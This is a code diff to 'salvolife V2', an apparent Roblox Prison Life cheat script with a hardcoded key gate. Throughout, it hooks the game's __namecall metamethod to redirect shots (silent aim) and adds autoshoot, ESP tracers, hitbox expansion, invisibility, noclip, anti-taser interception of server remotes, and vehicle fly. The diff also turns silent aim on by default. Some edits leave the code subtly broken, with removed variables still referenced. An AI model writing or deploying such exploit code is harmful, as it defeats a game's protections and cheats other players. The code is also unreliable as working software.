@@ -1,10 +1,14 @@
--- salvolife (merged Prison Life client script - Discord removed)
+-- Main Script Kayen Hub | Prison Life (salvolife V2 Key Gate)
+
+local REQUIRED_PASSWORD = "rylo4k"
+local GUI_NAME = "salvolife V2"
+local isUnlocked = false
 
 local Players = game:GetService("Players")
 local RunService = game:GetService("RunService")
 local UserInputService = game:GetService("UserInputService")
 local Lighting = game:GetService("Lighting")
-local Workspace = game:GetService("Workspace")
+local HttpService = game:GetService("HttpService")
 local GuiService = game:GetService("GuiService")
 local ReplicatedStorage = game:GetService("ReplicatedStorage")
 local TweenService = game:GetService("TweenService")
@@ -16,27 +20,15 @@ while not player do
     task.wait()
     player = Players.LocalPlayer
 end
-local LocalPlayer = player
-local playerGui = player:WaitForChild("PlayerGui")
-local camera = Workspace.CurrentCamera
-local Camera = camera
-local defaultCameraFOV = camera.FieldOfView
 
-local CONFIG = {
-    Key = "rylo4k",
-    AimKey = Enum.KeyCode.Q,
-    FlyKey = Enum.KeyCode.F,
-    AimFOV = 120,
-    AimSmoothness = 0.16,
-    FlySpeed = 65,
-    VehicleFlySpeed = 90,
-    TeamCheck = true,
-    VisibleCheck = true,
-}
+local playerGui = player:WaitForChild("PlayerGui")
+local camera = workspace.CurrentCamera
+local defaultCameraFOV = camera.FieldOfView
+local mouse = player:GetMouse()
 
 -- ============ SETTINGS ============
 getgenv().SilentAimSettings = {
-    Enabled = false,
+    Enabled = true,
     ForceFieldCheck = true,
     TargetPart = "HumanoidRootPart",
     Method = "Raycast",
@@ -68,8 +60,6 @@ getgenv().SilentAimSettings = {
     InfiniteJumpEnabled = false,
     InvisibleEnabled = false,
     AntiInvisibleEnabled = false,
-    HeadlessEnabled = false,
-    KorbloxEnabled = false,
     TargetOnPlayer = {},
     IgnoreTargets = {},
     AimMode = "FOV",
@@ -102,45 +92,16 @@ getgenv().SilentAimSettings = {
     TargetCustomText = "Target",
     ESPNameTextSize = 12,
     ESPTargetNameTextSize = 12,
-    VehicleFlyEnabled = false,
-    VehicleFlyHeight = 0,
-    VehicleMaxSpeedEnabled = false,
-    VehicleMaxSpeed = 110,
-    FastSwitchKeyCode = nil,
-    VehicleFlyKeyCode = nil,
 }
 
 local Settings = getgenv().SilentAimSettings
-local unlocked = false
 local currentSkybox = nil
 local smoothedTargetPosition = nil
 local currentTarget = nil
 local lastTargetPlayer = nil
 local shootRemote = nil
-local AutoShootRaycastInProgress = false
-local Library = getgenv().Library
 
-local function notifyUI(title, description, duration)
-    if Library and typeof(Library.Notify) == "function" then
-        pcall(function()
-            Library:Notify({
-                Title = title,
-                Description = description,
-                Time = duration or 3,
-            })
-        end)
-    else
-        pcall(function()
-            StarterGui:SetCore("SendNotification", {
-                Title = title,
-                Text = description,
-                Duration = duration or 3,
-            })
-        end)
-    end
-end
-
--- ============ FOV CIRCLE (GUI) ============
+-- ============ FOV ============
 local screenGui = Instance.new("ScreenGui")
 screenGui.Name = "FOVGui"
 screenGui.ResetOnSpawn = false
@@ -158,7 +119,7 @@ Instance.new("UIStroke", fovCircle).Color = Settings.FOVColor
 fovCircle.UIStroke.Thickness = Settings.FOVThickness
 fovCircle.Visible = false
 
-local function toggleFOVCircle(hide)
+function toggleFOVCircle(hide)
     local stroke = fovCircle:FindFirstChild("UIStroke")
     if stroke then
         stroke.Enabled = not hide
@@ -166,7 +127,7 @@ local function toggleFOVCircle(hide)
 end
 
 -- ============ FORCEFIELD CHECK ============
-local function toggleForceFieldCheck(enabled)
+function toggleForceFieldCheck(enabled)
     Settings.ForceFieldCheck = enabled
 end
 
@@ -183,7 +144,7 @@ local function removeTracerBeam(plr)
 end
 
 local function removeAllTracerBeams()
-    for plr in pairs(tracerBeams) do
+    for plr, _ in pairs(tracerBeams) do
         removeTracerBeam(plr)
     end
 end
@@ -238,7 +199,7 @@ local function updateTracerBeam(plr)
 end
 
 local function getCurrentTargetPlayer()
-    if unlocked and Settings.Enabled and currentTarget and currentTarget.Parent then
+    if isUnlocked and Settings.Enabled and currentTarget and currentTarget.Parent then
         local targetChar = currentTarget.Parent
         if targetChar:IsA("Model") then
             return Players:GetPlayerFromCharacter(targetChar)
@@ -248,7 +209,7 @@ local function getCurrentTargetPlayer()
 end
 
 local function updateAllTracerBeams()
-    if not unlocked or not Settings.ESPEnabled or not Settings.TracerESPEnabled then
+    if not isUnlocked or not Settings.ESPEnabled or not Settings.TracerESPEnabled then
         removeAllTracerBeams()
         return
     end
@@ -282,7 +243,7 @@ local function updateAllTracerBeams()
             end
         end
     end
-    for plr in pairs(tracerBeams) do
+    for plr, _ in pairs(tracerBeams) do
         if not plr.Parent or plr == player then
             removeTracerBeam(plr)
         end
@@ -308,7 +269,7 @@ local function updateFOVPosition()
     end
 end
 
--- ============ TARGETING & SILENT AIM ============
+-- ============ MAIN FUNCTIONS ============
 local function isVisible(targetCharacter)
     if not targetCharacter then return false end
     local targetHRP = targetCharacter:FindFirstChild("HumanoidRootPart")
@@ -319,9 +280,9 @@ local function isVisible(targetCharacter)
     local origin = targetHRP.Position
     local direction = localHRP.Position - origin
     local params = RaycastParams.new()
-    params.FilterType = Enum.RaycastFilterType.Exclude
+    params.FilterType = Enum.RaycastFilterType.Blacklist
     params.FilterDescendantsInstances = { player.Character, targetCharacter }
-    local result = Workspace:Raycast(origin, direction, params)
+    local result = workspace:Raycast(origin, direction, params)
     return result == nil
 end
 
@@ -376,6 +337,7 @@ local function isValidTarget(plr)
     return true
 end
 
+-- ============ RANDOM TARGET PART ============
 local RandomPartNames = { "Head", "Torso", "Left Arm", "Right Arm", "Left Leg", "Right Leg", "HumanoidRootPart" }
 local CurrentRandomPart = "HumanoidRootPart"
 task.spawn(function()
@@ -393,7 +355,6 @@ local function getEffectiveTargetPart()
 end
 
 local function getClosestTarget()
-    if not unlocked then return nil end
     if Settings.TargetOnPlayer and #Settings.TargetOnPlayer > 0 then
         local closestTargetPart = nil
         local closestTargetDist = math.huge
@@ -407,9 +368,12 @@ local function getClosestTarget()
                         local screenCenter = Vector2.new(camera.ViewportSize.X / 2, camera.ViewportSize.Y / 2)
                         local mousePos = getAdjustedMousePosition()
                         local useMouse = not UserInputService.TouchEnabled
-                        local screenDist = useMouse
-                            and (Vector2.new(screenPos.X, screenPos.Y) - Vector2.new(mousePos.X, mousePos.Y)).Magnitude
-                            or (Vector2.new(screenPos.X, screenPos.Y) - screenCenter).Magnitude
+                        local screenDist
+                        if useMouse then
+                            screenDist = (Vector2.new(screenPos.X, screenPos.Y) - Vector2.new(mousePos.X, mousePos.Y)).Magnitude
+                        else
+                            screenDist = (Vector2.new(screenPos.X, screenPos.Y) - screenCenter).Magnitude
+                        end
                         if screenDist < closestTargetDist then
                             closestTargetPart = part
                             closestTargetDist = screenDist
@@ -452,9 +416,12 @@ local function getClosestTarget()
             if part then
                 local screenPos, onScreen = camera:WorldToViewportPoint(part.Position)
                 if onScreen then
-                    local screenDist = useMouse
-                        and (Vector2.new(screenPos.X, screenPos.Y) - Vector2.new(mousePos.X, mousePos.Y)).Magnitude
-                        or (Vector2.new(screenPos.X, screenPos.Y) - screenCenter).Magnitude
+                    local screenDist
+                    if useMouse then
+                        screenDist = (Vector2.new(screenPos.X, screenPos.Y) - Vector2.new(mousePos.X, mousePos.Y)).Magnitude
+                    else
+                        screenDist = (Vector2.new(screenPos.X, screenPos.Y) - screenCenter).Magnitude
+                    end
                     if screenDist <= Settings.FOVRadius then
                         local worldDist = (part.Position - localRoot.Position).Magnitude
                         if worldDist < shortestDistance then
@@ -469,7 +436,8 @@ local function getClosestTarget()
     return closest
 end
 
--- Silent Aim hook by 7zz
+-- ============ SILENT AIM HOOK ============
+-- Silent Aim Method by 7zz
 local ExpectedArguments = {
     FindPartOnRayWithIgnoreList = { ArgCountRequired = 3, Args = { "Instance", "Ray", "table", "boolean", "boolean" } },
     FindPartOnRayWithWhitelist = { ArgCountRequired = 3, Args = { "Instance", "Ray", "table", "boolean" } },
@@ -520,11 +488,9 @@ local function getRedirectedDirection(Origin, OriginalDirection)
     return nil
 end
 
-local playHitSound, playKillSound
-
 -- ============ HIT LOGS ============
 local function registerHit(result)
-    if not unlocked or not result then return end
+    if not isUnlocked or not result then return end
     local hitPart
     if typeof(result) == "Instance" then
         hitPart = result
@@ -536,8 +502,12 @@ local function registerHit(result)
     if not char then return end
     local hitPlayer = Players:GetPlayerFromCharacter(char)
     if not hitPlayer or hitPlayer == player then return end
-    if Settings.HitLogsEnabled then
-        notifyUI("Hit Logs", "You hit " .. hitPlayer.Name, 3)
+    if Settings.HitLogsEnabled and Library then
+        Library:Notify({
+            Title = "Hit Logs",
+            Description = "You hit " .. hitPlayer.Name,
+            Time = 3,
+        })
     end
     if playHitSound then playHitSound() end
 end
@@ -591,7 +561,7 @@ oldNamecall = hookmetamethod(game, "__namecall", newcclosure(function(...)
     local Arguments = { ... }
     local self = Arguments[1]
 
-    if unlocked and Method == "Play" and self.ClassName == "Sound" and not checkcaller() then
+    if isUnlocked and Method == "Play" and self.ClassName == "Sound" and not checkcaller() then
         local tool = self.Parent and self.Parent.Parent
         local localChar = player.Character
         if localChar and tool and tool.Parent == localChar and tool.ClassName == "Tool" and tool:GetAttribute("ToolType") == "Gun" then
@@ -603,7 +573,7 @@ oldNamecall = hookmetamethod(game, "__namecall", newcclosure(function(...)
         end
     end
 
-    if unlocked and shootRemote and self == shootRemote and Method == "FireServer" then
+    if isUnlocked and shootRemote and self == shootRemote and Method == "FireServer" then
         local bulletData = Arguments[2]
         local firstPellet = type(bulletData) == "table" and bulletData[1] or nil
         local hitInstance = firstPellet and firstPellet[3] or nil
@@ -617,7 +587,7 @@ oldNamecall = hookmetamethod(game, "__namecall", newcclosure(function(...)
         end)
     end
 
-    if unlocked and self == Workspace and not checkcaller() then
+    if isUnlocked and self == workspace and not checkcaller() then
         local Origin, Direction = tryGetOriginDirection(Method, Arguments)
         if Origin and Direction and isLocalPlayerShooting(Arguments, Method, Origin, Direction) then
             if Settings.Enabled and Settings.Method:lower() == Method:lower() and not AutoShootRaycastInProgress then
@@ -649,7 +619,7 @@ end))
 -- ============ MAIN LOOP ============
 task.spawn(function()
     while task.wait(0.1) do
-        if unlocked and Settings.Enabled then
+        if isUnlocked and Settings.Enabled then
             currentTarget = getClosestTarget()
         else
             currentTarget = nil
@@ -658,7 +628,39 @@ task.spawn(function()
 end)
 
 local MaxSmoothTime = 1.5
-local applyESP, removeESP, updateESP
+RunService.RenderStepped:Connect(function(deltaTime)
+    if not isUnlocked then return end
+    if workspace.CurrentCamera then
+        if Settings.CameraFOVEnabled and Settings.CameraFOV then
+            workspace.CurrentCamera.FieldOfView = Settings.CameraFOV
+        else
+            workspace.CurrentCamera.FieldOfView = defaultCameraFOV
+        end
+    end
+    updateFOVPosition()
+    if fovCircle then
+        fovCircle.Visible = Settings.Enabled and Settings.FOVEnabled
+        fovCircle.Size = UDim2.new(0, Settings.FOVRadius * 2, 0, Settings.FOVRadius * 2)
+        if fovCircle:FindFirstChild("UIStroke") then
+            fovCircle.UIStroke.Thickness = Settings.FOVThickness
+        end
+    end
+    if Settings.Enabled and currentTarget and currentTarget.Parent then
+        if not smoothedTargetPosition then
+            smoothedTargetPosition = currentTarget.Position
+        else
+            local tau = Settings.Smoothing * MaxSmoothTime
+            local alpha = 1
+            if tau > 0.0001 then
+                alpha = 1 - math.exp(-deltaTime / tau)
+            end
+            smoothedTargetPosition = smoothedTargetPosition:Lerp(currentTarget.Position, alpha)
+        end
+    else
+        smoothedTargetPosition = nil
+    end
+    updateAllTracerBeams()
+end)
 
 local function resetAllHighlights()
     for _, plr in ipairs(Players:GetPlayers()) do
@@ -769,7 +771,7 @@ getgenv().SetTargetCustomText = function(text)
 end
 
 local function updateESPSync()
-    if not unlocked or not Settings.ESPEnabled then return end
+    if not isUnlocked or not Settings.ESPEnabled then return end
     resetAllHighlights()
     local targetPlayer = getCurrentTargetPlayer()
     if targetPlayer and targetPlayer.Character then
@@ -780,7 +782,7 @@ local function updateESPSync()
 end
 
 RunService.RenderStepped:Connect(function()
-    if unlocked and Settings.ESPEnabled then
+    if isUnlocked and Settings.ESPEnabled then
         updateESPSync()
     end
 end)
@@ -788,7 +790,7 @@ end)
 -- ============ ESP AUTO REFRESH ============
 task.spawn(function()
     while task.wait(0.5) do
-        if unlocked and Settings.ESPEnabled and applyESP and removeESP then
+        if isUnlocked and Settings.ESPEnabled then
             for _, plr in ipairs(Players:GetPlayers()) do
                 if plr ~= player and plr.Character then
                     local hum = plr.Character:FindFirstChildOfClass("Humanoid")
@@ -805,7 +807,7 @@ end)
 
 -- ============ SPINBOT ============
 RunService.RenderStepped:Connect(function()
-    if unlocked and Settings.SpinbotSpeed > 0 then
+    if isUnlocked and Settings.SpinbotSpeed > 0 then
         local char = player.Character
         local hrp = char and char:FindFirstChild("HumanoidRootPart")
         if hrp then
@@ -852,7 +854,7 @@ end
 
 getgenv().SetNoclipEnabled = function(v)
     Settings.NoclipEnabled = v == true
-    if unlocked and Settings.NoclipEnabled then
+    if isUnlocked and Settings.NoclipEnabled then
         startNoclip()
     else
         stopNoclip()
@@ -861,7 +863,7 @@ end
 
 -- ============ INFINITE JUMP ============
 UserInputService.JumpRequest:Connect(function()
-    if unlocked and Settings.InfiniteJumpEnabled then
+    if isUnlocked and Settings.InfiniteJumpEnabled then
         local char = player.Character
         local humanoid = char and char:FindFirstChildOfClass("Humanoid")
         if humanoid then
@@ -874,7 +876,7 @@ getgenv().SetInfiniteJumpEnabled = function(v)
     Settings.InfiniteJumpEnabled = v == true
 end
 
--- ============ INVISIBLE & ANTI-INVISIBLE ============
+-- ============ INVISIBLE ============
 -- Method by A2Flacko
 local InvisibleRealCFrame = nil
 local InvisibleAnimationTrack = nil
@@ -953,7 +955,7 @@ local function startInvisible()
     rootPart.Transparency = 1
     pcall(function() RunService:UnbindFromRenderStep(InvisibleRenderKey) end)
     RunService:BindToRenderStep(InvisibleRenderKey, Enum.RenderPriority.Camera.Value - 1, function()
-        if unlocked and Settings.InvisibleEnabled and InvisibleRealCFrame and rootPart.Parent then
+        if isUnlocked and Settings.InvisibleEnabled and InvisibleRealCFrame and rootPart.Parent then
             rootPart.CFrame = InvisibleRealCFrame
             if InvisibleAnimationTrack then
                 InvisibleAnimationTrack:AdjustWeight(0.001)
@@ -963,7 +965,7 @@ local function startInvisible()
 end
 
 RunService.Heartbeat:Connect(function()
-    if not unlocked or not Settings.InvisibleEnabled then return end
+    if not isUnlocked or not Settings.InvisibleEnabled then return end
     local character = player.Character
     local humanoid = character and character:FindFirstChildOfClass("Humanoid")
     local rootPart = character and character:FindFirstChild("HumanoidRootPart")
@@ -979,8 +981,8 @@ RunService.Heartbeat:Connect(function()
     end
 end)
 
-player.CharacterAdded:Connect(function()
-    if unlocked and Settings.InvisibleEnabled then
+player.CharacterAdded:Connect(function(character)
+    if isUnlocked and Settings.InvisibleEnabled then
         task.wait(0.5)
         startInvisible()
     end
@@ -988,7 +990,7 @@ end)
 
 getgenv().SetInvisibleEnabled = function(v)
     Settings.InvisibleEnabled = v == true
-    if unlocked and Settings.InvisibleEnabled then
+    if isUnlocked and Settings.InvisibleEnabled then
         startInvisible()
     else
         stopInvisible()
@@ -1043,7 +1045,7 @@ local AntiInvisibleWhitelist = {
 }
 
 pcall(function()
-    for _, animation in ipairs(ReplicatedStorage:GetDescendants()) do
+    for _, animation in ipairs(game:GetService("ReplicatedStorage"):GetDescendants()) do
         if animation:IsA("Animation") then
             AntiInvisibleWhitelist[animation.AnimationId] = true
         end
@@ -1058,7 +1060,7 @@ local function watchAnimationTrack(track)
         repeat
             track:AdjustWeight(0, 0)
             task.wait()
-        until not (track.IsPlaying and unlocked and Settings.AntiInvisibleEnabled)
+        until not (track.IsPlaying and isUnlocked and Settings.AntiInvisibleEnabled)
         AntiInvisibleThreads[track] = nil
     end)
 end
@@ -1069,13 +1071,13 @@ local function hookCharacterAnimations(character)
     local animator = humanoid:WaitForChild("Animator", 5)
     if not animator then return end
     local connection = animator.AnimationPlayed:Connect(function(track)
-        if unlocked and Settings.AntiInvisibleEnabled then
+        if isUnlocked and Settings.AntiInvisibleEnabled then
             watchAnimationTrack(track)
         end
     end)
     AntiInvisibleConnections[character] = connection
     for _, track in ipairs(animator:GetPlayingAnimationTracks()) do
-        if unlocked and Settings.AntiInvisibleEnabled then
+        if isUnlocked and Settings.AntiInvisibleEnabled then
             watchAnimationTrack(track)
         end
     end
@@ -1098,7 +1100,6 @@ getgenv().SetAntiInvisibleEnabled = function(v)
     Settings.AntiInvisibleEnabled = v == true
 end
 
--- ============ HEADLESS & KORBLOX ============
 local HeadlessMeshId = "rbxassetid://1095708"
 local KorbloxMeshId = "rbxassetid://101851696"
 local KorbloxTextureId = "rbxassetid://101851254"
@@ -1136,20 +1137,20 @@ end
 
 getgenv().SetHeadlessEnabled = function(v)
     Settings.HeadlessEnabled = v == true
-    if unlocked and Settings.HeadlessEnabled and player.Character then
+    if isUnlocked and Settings.HeadlessEnabled and player.Character then
         applyHeadless(player.Character)
     end
 end
 
 getgenv().SetKorbloxEnabled = function(v)
     Settings.KorbloxEnabled = v == true
-    if unlocked and Settings.KorbloxEnabled and player.Character then
+    if isUnlocked and Settings.KorbloxEnabled and player.Character then
         applyKorblox(player.Character)
     end
 end
 
 player.CharacterAdded:Connect(function(character)
-    if not unlocked then return end
+    if not isUnlocked then return end
     task.wait(1)
     if Settings.HeadlessEnabled then applyHeadless(character) end
     if Settings.KorbloxEnabled then applyKorblox(character) end
@@ -1158,7 +1159,7 @@ end)
 -- ============ ANTI SIT ============
 local antiSitConnections = {}
 local function disconnectAntiSit()
-    for _, connection in ipairs(antiSitConnections) do
+    for _, connection in antiSitConnections do
         connection:Disconnect()
     end
     antiSitConnections = {}
@@ -1170,7 +1171,7 @@ local function hookAntiSit(char)
     local humanoid = char:WaitForChild("Humanoid", 5)
     if not humanoid then return end
     table.insert(antiSitConnections, humanoid.Seated:Connect(function(active, seatPart)
-        if not unlocked or not Settings.AntiSitEnabled then return end
+        if not isUnlocked or not Settings.AntiSitEnabled then return end
         if active and seatPart and not seatPart:IsA("VehicleSeat") then
             humanoid.Jump = true
             humanoid.Sit = false
@@ -1192,7 +1193,7 @@ local antiTaseConnection = nil
 
 local function startAntiTase()
     if antiTaseConnection then
-        pcall(task.cancel, antiTaseConnection)
+        antiTaseConnection:Disconnect()
         antiTaseConnection = nil
     end
     antiTaseConnection = task.spawn(function()
@@ -1200,11 +1201,11 @@ local function startAntiTase()
         pcall(function()
             remote = ReplicatedStorage:WaitForChild("GunRemotes", 5):WaitForChild("PlayerTased", 5)
         end)
-        while antiTaseEnabled and unlocked do
+        while antiTaseEnabled and isUnlocked do
             if remote then
                 local ok, connections = pcall(getconnections, remote.OnClientEvent)
                 if ok then
-                    for _, conn in ipairs(connections) do
+                    for _, conn in connections do
                         conn:Disable()
                     end
                 end
@@ -1224,16 +1225,16 @@ local function stopAntiTase()
         local remote = ReplicatedStorage:WaitForChild("GunRemotes", 5):WaitForChild("PlayerTased", 5)
         local ok, connections = pcall(getconnections, remote.OnClientEvent)
         if ok then
-            for _, conn in ipairs(connections) do
+            for _, conn in connections do
                 conn:Enable()
             end
         end
     end)
 end
 
-local function setAntiTaseEnabled(enabled)
-    antiTaseEnabled = enabled == true
-    if unlocked and antiTaseEnabled then
+function setAntiTaseEnabled(enabled)
+    antiTaseEnabled = enabled
+    if isUnlocked and enabled then
         startAntiTase()
     else
         stopAntiTase()
@@ -1305,7 +1306,7 @@ local function startGunSwitch()
         gunSwitchConnection = nil
     end
     gunSwitchConnection = task.spawn(function()
-        while unlocked and Settings.GunSwitchEnabled do
+        while isUnlocked and Settings.GunSwitchEnabled do
             local char = player.Character
             if not char or not char:FindFirstChild("Humanoid") or char.Humanoid.Health <= 0 then
                 task.wait()
@@ -1318,7 +1319,7 @@ local function startGunSwitch()
                 continue
             end
             for _, weaponName in ipairs(weaponList) do
-                if not unlocked or not Settings.GunSwitchEnabled then break end
+                if not isUnlocked or not Settings.GunSwitchEnabled then break end
                 local weapon = player.Backpack:FindFirstChild(weaponName)
                 if weapon then
                     pcall(function() humanoid:EquipTool(weapon) end)
@@ -1331,7 +1332,7 @@ end
 
 getgenv().ToggleGunSwitch = function(enabled)
     Settings.GunSwitchEnabled = enabled == true
-    if unlocked and Settings.GunSwitchEnabled then
+    if isUnlocked and Settings.GunSwitchEnabled then
         startGunSwitch()
     else
         if gunSwitchConnection then
@@ -1345,7 +1346,7 @@ getgenv().ToggleGunSwitch = function(enabled)
 end
 
 player.CharacterAdded:Connect(function()
-    if unlocked and Settings.GunSwitchEnabled then
+    if isUnlocked and Settings.GunSwitchEnabled then
         task.wait(0.1)
         startGunSwitch()
     end
@@ -1394,7 +1395,7 @@ local function applyHitbox(plr)
 end
 
 RunService.Heartbeat:Connect(function()
-    if not unlocked or not Settings.HitboxExpanderEnabled then
+    if not isUnlocked or not Settings.HitboxExpanderEnabled then
         for hrp in pairs(hitboxModified) do
             resetHitbox(hrp)
         end
@@ -1415,10 +1416,8 @@ Players.PlayerRemoving:Connect(function(plr)
     end
 end)
 
--- ============ GET WEAPONS ============
 local gettingWeapon = false
 local OriginalGetWeaponsPosition = nil
-
 local function getWeapon(ToolName)
     if gettingWeapon then return end
     gettingWeapon = true
@@ -1437,7 +1436,7 @@ local function getWeapon(ToolName)
         return
     end
     local Giver
-    for _, v in ipairs(Workspace:GetDescendants()) do
+    for _, v in ipairs(workspace:GetDescendants()) do
         if v.Name == "TouchGiver" and v:GetAttribute("ToolName") == ToolName then
             Giver = v:FindFirstChildWhichIsA("BasePart")
             break
@@ -1502,7 +1501,7 @@ local function getWeapon(ToolName)
 end
 
 getgenv().GetWeapons = function()
-    if not unlocked then return end
+    if not isUnlocked then return end
     task.spawn(function()
         local Char = player.Character
         local Root = Char and Char:FindFirstChild("HumanoidRootPart")
@@ -1518,7 +1517,7 @@ getgenv().GetWeapons = function()
 end
 
 player.CharacterAdded:Connect(function(Character)
-    if not unlocked or not Settings.AutoGetWeapons then return end
+    if not isUnlocked or not Settings.AutoGetWeapons then return end
     task.spawn(function()
         Character:WaitForChild("HumanoidRootPart", 5)
         local StartTime = tick()
@@ -1534,7 +1533,7 @@ end)
 
 -- ============ INFINITE STAMINA ============
 RunService.Heartbeat:Connect(function()
-    if not unlocked then return end
+    if not isUnlocked then return end
     local char = player.Character
     if not char then return end
     local antiJump = char:FindFirstChild("AntiJump")
@@ -1543,8 +1542,8 @@ RunService.Heartbeat:Connect(function()
     end
 end)
 
--- ============ VEHICLE MOD, FLY & SPEED ============
-local carContainer = Workspace:WaitForChild("CarContainer")
+-- ============ VEHICLE MOD ============
+local carContainer = workspace:WaitForChild("CarContainer")
 local listcars = {}
 local carNameLookup = {}
 
@@ -1660,7 +1659,7 @@ local function teleportCarToMe(carName)
         end
     end
     task.spawn(function()
-        for _ = 1, 20 do
+        for attempt = 1, 20 do
             if not character or not character:FindFirstChild("HumanoidRootPart") then break end
             pcall(function() character:PivotTo(vehicleSeat.CFrame + Vector3.new(0, 1, 0)) end)
             task.wait()
@@ -1687,18 +1686,11 @@ local function teleportCarToMe(carName)
     return success
 end
 
-getgenv().FlipVehicle = function()
-    if unlocked then flipCarVertical() end
-end
-getgenv().RefreshCarList = function()
-    refreshCarList()
-    return listcars
-end
-getgenv().BringCar = function(carName)
-    if unlocked and carName then teleportCarToMe(carName) end
-end
+getgenv().FlipVehicle = function() if isUnlocked then flipCarVertical() end end
+getgenv().RefreshCarList = function() refreshCarList(); return listcars end
+getgenv().BringCar = function(carName) if isUnlocked and carName then teleportCarToMe(carName) end end
 getgenv().TeleportToCar = function(carName)
-    if not unlocked then return end
+    if not isUnlocked then return end
     local car = carNameLookup[carName]
     if car then
         local vehicleseat = car:FindFirstChild("VehicleSeat", true)
@@ -1708,20 +1700,21 @@ getgenv().TeleportToCar = function(carName)
     end
 end
 
+-- ============ VEHICLE FLY ============
 task.spawn(function()
     local MOVE_STEP = 1
     local TOL = 0.1
     local baseY, targetY, lastSlider = nil, nil, nil
     while true do
         task.wait()
-        if not unlocked or not Settings.VehicleFlyEnabled then
+        if not isUnlocked or not Settings.VehicleFlyEnabled then
             baseY, targetY, lastSlider = nil, nil, nil
-            if Workspace:FindFirstChild("CarPart") then Workspace.CarPart:Destroy() end
+            if workspace:FindFirstChild("CarPart") then workspace.CarPart:Destroy() end
             continue
         end
         local car = findLocalCar()
         if not car then
-            if Workspace:FindFirstChild("CarPart") then Workspace.CarPart:Destroy() end
+            if workspace:FindFirstChild("CarPart") then workspace.CarPart:Destroy() end
             baseY, targetY, lastSlider = nil, nil, nil
             continue
         end
@@ -1731,7 +1724,7 @@ task.spawn(function()
         local curCF = main.CFrame
         local curPos = curCF.Position
         local sliderVal = Settings.VehicleFlyHeight or 0
-        if not Workspace:FindFirstChild("CarPart") then
+        if not workspace:FindFirstChild("CarPart") then
             local p = Instance.new("Part")
             p.Size = Vector3.new(100, 1, 100)
             p.Name = "CarPart"
@@ -1740,7 +1733,7 @@ task.spawn(function()
             p.Material = Enum.Material.SmoothPlastic
             p.Color = Color3.fromRGB(100, 100, 100)
             p.Transparency = 1
-            p.Parent = Workspace
+            p.Parent = workspace
         end
         if not baseY then
             baseY = curPos.Y
@@ -1764,7 +1757,7 @@ end)
 
 RunService.Heartbeat:Connect(function()
     pcall(function()
-        local carPart = Workspace:FindFirstChild("CarPart")
+        local carPart = workspace:FindFirstChild("CarPart")
         if not carPart then return end
         local car = findLocalCar()
         if not car or not car:FindFirstChild("Wheels") then return end
@@ -1774,10 +1767,11 @@ RunService.Heartbeat:Connect(function()
     end)
 end)
 
+-- ============ VEHICLE SPEED ============
 local VehicleTorqueDefault = 5
 local VehicleTurnSpeedDefault = 5
 RunService.RenderStepped:Connect(function()
-    if not unlocked then return end
+    if not isUnlocked then return end
     local car = findLocalCar()
     if car then
         local rwd = car:FindFirstChild("RWD")
@@ -1812,18 +1806,14 @@ end)
 -- ============ AUTOSHOOT ============
 pcall(function()
     local gunRemotes = ReplicatedStorage:WaitForChild("GunRemotes", 5)
-    if gunRemotes then
-        shootRemote = gunRemotes:WaitForChild("ShootEvent", 5)
-    end
+    if gunRemotes then shootRemote = gunRemotes:WaitForChild("ShootEvent", 5) end
 end)
 
 local AutoShootGunTracers = nil
 pcall(function()
     local sharedModules = ReplicatedStorage:WaitForChild("SharedModules", 5)
     local tracersModule = sharedModules and sharedModules:WaitForChild("GunTracers", 5)
-    if tracersModule then
-        AutoShootGunTracers = require(tracersModule)
-    end
+    if tracersModule then AutoShootGunTracers = require(tracersModule) end
 end)
 
 local function getEquippedWeapon()
@@ -1839,6 +1829,7 @@ local autoShootParams = RaycastParams.new()
 autoShootParams.FilterType = Enum.RaycastFilterType.Exclude
 autoShootParams.CollisionGroup = "ClientBullet"
 local lastAutoShotByWeapon = {}
+local AutoShootRaycastInProgress = false
 
 local function updateAmmoLabel(weapon, currentAmmo)
     local ok, gunFrame = pcall(function()
@@ -1871,7 +1862,7 @@ local function castPelletRay(weapon, origin, aimPoint, spreadRadius)
     local rollAngle = 360 - 720 * math.random()
     local direction = (lookCFrame * CFrame.Angles(0, 0, math.rad(rollAngle)) * CFrame.Angles(0, roll * spreadRadius, 0)).LookVector * range
     AutoShootRaycastInProgress = true
-    local result = Workspace:Raycast(origin, direction, autoShootParams)
+    local result = workspace:Raycast(origin, direction, autoShootParams)
     AutoShootRaycastInProgress = false
     local hitInstance = result and result.Instance or nil
     local hitPosition = result and result.Position or (origin + direction)
@@ -1884,7 +1875,8 @@ local function performAutoShot(weapon)
     local behavior = weapon:GetAttribute("Behavior")
     local reloadSession = weapon:GetAttribute("Local_ReloadSession") or 0
     local currentAmmo = weapon:GetAttribute("Local_CurrentAmmo") or 0
-    if reloadSession ~= 0 or currentAmmo <= 0 then return end
+    if reloadSession ~= 0 then return end
+    if currentAmmo <= 0 then return end
     local char = player.Character
     local head = char and char:FindFirstChild("Head")
     if not head then return end
@@ -1939,7 +1931,7 @@ local function performAutoShot(weapon)
 end
 
 RunService.Heartbeat:Connect(function()
-    if not unlocked or not shootRemote then return end
+    if not isUnlocked or not shootRemote then return end
     if not Settings.Enabled or not Settings.Autoshoot then return end
     if not currentTarget or not currentTarget.Parent then return end
     local char = player.Character
@@ -1957,6 +1949,34 @@ RunService.Heartbeat:Connect(function()
     performAutoShot(weapon)
 end)
 
+-- ============ KEYBINDS ============
+UserInputService.InputBegan:Connect(function(input, processed)
+    if processed or not isUnlocked then return end
+    if Settings.FastSwitchKeyCode and input.KeyCode == Settings.FastSwitchKeyCode then return end
+    if Settings.VehicleFlyKeyCode and input.KeyCode == Settings.VehicleFlyKeyCode then
+        Settings.VehicleFlyEnabled = not Settings.VehicleFlyEnabled
+        return
+    end
+    if input.KeyCode == Enum.KeyCode.E or input.KeyCode == Enum.KeyCode.LeftControl then
+        Settings.Enabled = not Settings.Enabled
+        if fovCircle then
+            fovCircle.Visible = Settings.Enabled and Settings.FOVEnabled
+        end
+        if not Settings.Enabled then
+            currentTarget = nil
+            smoothedTargetPosition = nil
+        end
+    end
+end)
+
+player.CharacterAdded:Connect(function()
+    camera.CameraType = Enum.CameraType.Custom
+    if isUnlocked and Settings.ESPEnabled then
+        task.wait(0.5)
+        updateESP()
+    end
+end)
+
 -- ============ SKYBOXES ============
 local skyboxes = {
     ["Gray Skybox"] = { SkyboxBk = "rbxassetid://154987705", SkyboxDn = "rbxassetid://154987705", SkyboxFt = "rbxassetid://154987705", SkyboxLf = "rbxassetid://154987705", SkyboxRt = "rbxassetid://154987705", SkyboxUp = "rbxassetid://154987705" },
@@ -1972,7 +1992,7 @@ local skyboxes = {
